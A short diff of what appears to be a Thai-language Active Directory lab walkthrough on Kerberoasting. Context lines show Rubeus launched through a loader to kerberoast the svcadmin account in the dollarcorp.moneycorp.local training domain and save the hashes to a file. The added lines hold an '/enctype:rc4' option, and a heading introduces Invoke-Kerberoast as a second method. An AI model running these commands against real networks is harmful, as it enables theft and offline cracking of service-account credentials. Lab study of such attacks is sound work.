@@ -40,6 +40,10 @@ C:\AD\Tools\Loader.txt -path C:\AD\Tools\Rubeus.exe -args "kerberoast" "/outfile
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args kerberoast /user:svcadmin /simple /rc4opsec /domain:dollarcorp.moneycorp.local /outfile:C:\AD\Tools\hashes.txt 
 ```
 
+```
+ /enctype:rc4
+```
+
 **วิธีที่ 2: Invoke-Kerberoast (PowerShell)**
 
 ```powershell
